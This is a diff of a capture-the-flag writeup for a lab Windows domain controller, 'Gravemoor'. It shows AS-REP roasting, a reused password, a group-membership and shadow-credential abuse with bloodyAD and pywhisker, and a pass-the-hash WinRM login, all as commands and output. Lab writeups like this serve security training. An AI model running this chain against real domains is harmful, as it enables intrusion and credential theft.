@@ -1,4 +1,6 @@
-## The box
+![cover](images/gravemoor/cover.jpg)
+
+## Overview
 
 Gravemoor is a medium Windows domain controller. This writeup covers the chain to the user flag, which is the stage we captured. The root stage on this box stayed unsolved, and the lanes we chased for it are documented at the end.
 
@@ -15,9 +17,11 @@ PORT     STATE SERVICE
 445/tcp  open  microsoft-ds
 5985/tcp open  wsman
 9389/tcp open  adws
+$ nxc smb 10.10.112.28
+SMB 10.10.112.28 445 DC01 [*] Windows Server 2022 Build 20348 (name:DC01) (domain:gravemoor.ulfr) (signing:False) (Null Auth:True)
 ```
 
-## AS-REP roast and password reuse
+## Foothold: AS-REP roast and password reuse
 
 The service account svc_helpdesk has preauth disabled, so the roast comes straight back and cracks to a friendly password:
 
@@ -39,9 +43,9 @@ SMB 10.10.112.28 445 DC01 [+] gravemoor.ulfr\a.asante:BettyBoop07!
 
 ![the AS-REP roast and the reused password](images/gravemoor/t1_asrep.png)
 
-## Helpdesk rights into WinRM
+## Enumeration: BloodHound and the delegation chain
 
-BloodHound shows a.asante holds AddMember on HELPDESKOPS, and HELPDESKOPS holds AddKeyCredentialLink on winrm_svc. Joining the group grants the shadow credential write, and the winrm_svc credential unlocks WinRM:
+BloodHound shows a.asante holds AddMember on HELPDESKOPS, and HELPDESKOPS holds AddKeyCredentialLink on winrm_svc. Joining the group grants the shadow credential write:
 
 ```bash
 $ bloodyAD --host 10.10.112.28 -d gravemoor.ulfr -u a.asante -p 'BettyBoop07!' \
@@ -51,6 +55,13 @@ $ pywhisker -d gravemoor.ulfr -u a.asante -p 'BettyBoop07!' --target winrm_svc -
 [*] KeyCredential generated with DeviceID: 85841471-29f4-22d6-7436-9bfef05e715f
 [+] Updated the msDS-KeyCredentialLink attribute of the target object
 [+] Saved PFX (#PKCS12) certificate & key at path: bY2Ldp0C.pfx
+```
+
+## User flag via WinRM
+
+The winrm_svc credential unlocks WinRM, and the user flag sits on the desktop:
+
+```bash
 $ nxc winrm 10.10.112.28 -u winrm_svc -H 757d445368902318bda6fc709fbc254f
 WINRM 10.10.112.28 5985 DC01 [+] gravemoor.ulfr\winrm_svc (Pwn3d!)
 $ nxc winrm 10.10.112.28 -u winrm_svc -H 757d445368902318bda6fc709fbc254f \
